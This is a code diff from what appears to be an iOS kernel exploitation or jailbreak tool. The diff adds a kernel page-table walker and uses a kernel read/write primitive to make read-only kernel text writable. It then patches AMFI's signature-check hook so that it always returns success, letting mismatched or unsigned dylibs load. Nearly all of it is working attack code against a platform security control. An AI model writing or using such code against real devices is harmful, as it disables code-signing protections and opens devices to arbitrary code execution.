@@ -78,16 +78,56 @@ static void purge_models(void) {
         L(@"[K] %lu models of the session removed in %.1f s", (unsigned long)n, CFAbsoluteTimeGetCurrent() - t0); });
 }
 
+// The kernel's page table (16K granule, xnu osfmk/arm64/proc_reg.h): L1 shift 36, L2 shift 25, L3 shift 14.
+// kernel_pmap_store (found by kpf) starts with tte (root table VA) and ttep (the same table's physical
+// address); delta = tte - ttep turns the physical address of a next-level table into a VA.
+static int pt_walk(uint64_t va, uint64_t *slot, uint64_t *entry) {
+    uint64_t kpm = krw_kernel_pmap_store();
+    if (!kpm) return -1;
+    uint64_t live = kpm + gInfo.kernelSlide, tte = 0, ttep = 0;
+    if (fc_kread(live, &tte, 8) || fc_kread(live + 8, &ttep, 8)) return -2;
+    if (!kptr(tte) || !ttep) return -3;
+    uint64_t delta = tte - ttep, table = tte;
+    for (int level = 1; level <= 3; level++) {
+        unsigned shift = level == 1 ? 36 : level == 2 ? 25 : 14;
+        uint64_t at = table + ((va >> shift) & 0x7ff) * 8, e = 0;
+        if (fc_kread(at, &e, 8)) return -4;
+        if (!(e & 1)) return -5;
+        if (level == 3) { *slot = at; *entry = e; return 0; }
+        if ((e & 3) == 1) return -6;                    // block mapping: no L3 entry
+        table = (e & 0x0000fffffffff000ull) + delta;
+    }
+    return -7;
+}
+
 // AMFI: make mpo_vnode_check_signature (found in the kernelcache by kpf) return 0 at once, so that
 // dyld's fcntl(F_ADDFILESIGS_RETURN) accepts a dylib whose signature does not match the host app.
+// The hook is in read-only kernel text: a store there faults. Flip its page table entry to writable from
+// krw (page table memory itself is writable), write, put the entry back.
 // The hook is entered with a signed LR (it opens with BTI c ; PACIBSP and ends with RETAB): keep the
 // landing pad and the signing instruction, then return: mov w0, #0 ; retab.
 static void amfi_apply(void) {
     uint64_t v = krw_amfi_vnode_check_signature();
     if (!v) { L(@"[K] amfi mpo_vnode_check_signature: not found in the kernelcache"); return; }
-    // Kernel text is read-only in the page table: a store there faults (write permission, level 3) and panics on
-    // both carriers (the socket memcpy as the ANE driver). The store stays off until the page-table entry is flipped.
-    L(@"[K] amfi mpo_vnode_check_signature at 0x%llx: not patched (kernel text is read-only)", v + gInfo.kernelSlide);
+    uint64_t live = v + gInfo.kernelSlide, hdr = 0;
+    if (fc_kread(live, &hdr, 8)) { L(@"[K] amfi mpo_vnode_check_signature: cannot read 0x%llx", live); return; }
+    uint32_t w0 = (uint32_t)hdr, w1 = (uint32_t)(hdr >> 32);
+    if (w0 != 0xd503245fu || (w1 != 0xd503237fu && w1 != 0xdac1a7feu)) {
+        L(@"[K] amfi mpo_vnode_check_signature at 0x%llx: unexpected prologue %08x %08x, not patched", live, w0, w1); return;
+    }
+    uint64_t at = live + 8, val = 0xd65f0fff52800000ull, slot = 0, pte = 0;
+    int pr = pt_walk(at, &slot, &pte);
+    if (pr) { L(@"[K] amfi: page table walk failed (%d) for 0x%llx", pr, at); return; }
+    L(@"[K] amfi: PTE at 0x%llx = %016llx (AP=%u, type=%llu)", slot, pte,
+      (unsigned)((pte >> 6) & 3), (unsigned long long)(pte & 3));
+    if ((pte & 3) != 3) { L(@"[K] amfi: the entry is not a page entry"); return; }
+    uint64_t wpte = pte & ~(3ull << 6);        // AP=00: EL1 read/write, EL0 no access
+    if (fc_kwrite64("amfi pte", slot, wpte, 0)) return;
+    int e = fc_kwrite64("amfi vnode_check_signature", at, val, 0);
+    int rr = fc_kwrite64("amfi pte restore", slot, pte, 0);
+    uint64_t chk = 0; fc_kread(at, &chk, 8);
+    L(@"[K] amfi mpo_vnode_check_signature at 0x%llx: %s (now %016llx; pte back %d)", live,
+      e ? "write failed" : "returning 0 from now on", chk, rr);
 }
 
 int kernel_run(void (*hook)(void)) {
